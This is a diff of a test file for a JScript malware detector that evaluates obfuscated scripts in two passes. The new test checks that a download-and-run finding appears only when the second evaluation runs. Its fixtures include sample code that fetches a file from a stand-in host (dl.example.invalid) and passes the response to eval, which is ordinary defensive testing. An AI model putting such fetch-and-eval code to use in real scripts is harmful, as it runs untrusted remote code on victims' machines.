@@ -1595,6 +1595,38 @@ test('two evaluations: a layer only the second found is a finding with what its 
   assert.equal(notes.filter(n => !n.second).length, 8);
 });
 
+test('two evaluations: a script whose first evaluation stops and reveals nothing is noted as without the second, which makes its finding', async () => {
+  // The answer is run, then a loop the first evaluation cannot follow
+  // spends the file's steps: without the second evaluation there is no
+  // finding and a note of the stop; with it, the finding the second's
+  // statement makes, and the same note. The finding is the second's
+  // alone: its layers have the second's room, not the file's.
+  const src = HOST2 + XHR + 'eval(x.responseText);\neval("var z = 1;");\nvar u = WScript.Arguments(0), n = 0; for (;;) { u(n); n++; }';
+  const one = async (model) => {
+    const d = new L.EncodedContentDetector();
+    d._ownScriptEvalBudget = SE.makeBudget({ maxSteps: 30000, ms: 60000 });
+    const real = L.JsEval.run;
+    L.JsEval.run = (s, b, p, o) => (model ? real(s, b, p, o) : real(s, b, p, Object.assign({}, o, { model: false })).map(x => Object.assign({ effects: [], needs: [], worldMore: { effects: 0, needs: 0, files: 0 }, model: null }, x)));
+    let c, f = [];
+    try { c = d._findJScriptObfuscationCandidates(src, { formatTag: 'js' }); } finally { L.JsEval.run = real; }
+    for (const x of c) f.push(await d._processScriptEvalCandidate(x, src));
+    const b = d._ownScriptEvalBudget;
+    return { c, f: f.filter(Boolean), first: plain((b.notes || []).filter(n => !n.second)), room: b.layerRoom === undefined ? SE.LAYER_TEXT : b.layerRoom, left: left(b) };
+  };
+  const off = await one(false), on = await one(true);
+  assert.match(String(off.c[0].stopped), /step budget/);
+  assert.equal(off.f.length, 0);
+  assert.equal(off.first.length, 1);
+  assert.match(off.first[0].what, /stopped before the end/);
+  assert.equal(on.f.length, 1);
+  assert.ok(on.f[0].iocs.some(i => i.type === PATTERN && /^Download and run: /.test(i.url)));
+  assert.ok(on.f[0].innerFindings.some(x => x.encoding === 'JScript eval'));
+  assert.equal(on.f[0]._asFirst, null);
+  assert.deepEqual(on.first, off.first);
+  assert.equal(on.room, off.room);
+  assert.deepEqual(on.left, off.left);
+});
+
 test('two evaluations: any member of WScript, in any case and through an alias, is something of a host: the second runs', async () => {
   const REST = 'x.open("GET", "http://dl.example.invalid/a.txt", false); x.send(); eval(x.responseText);';
   const A = 'the answer to GET http://dl.example.invalid/a.txt is run as code (eval)';
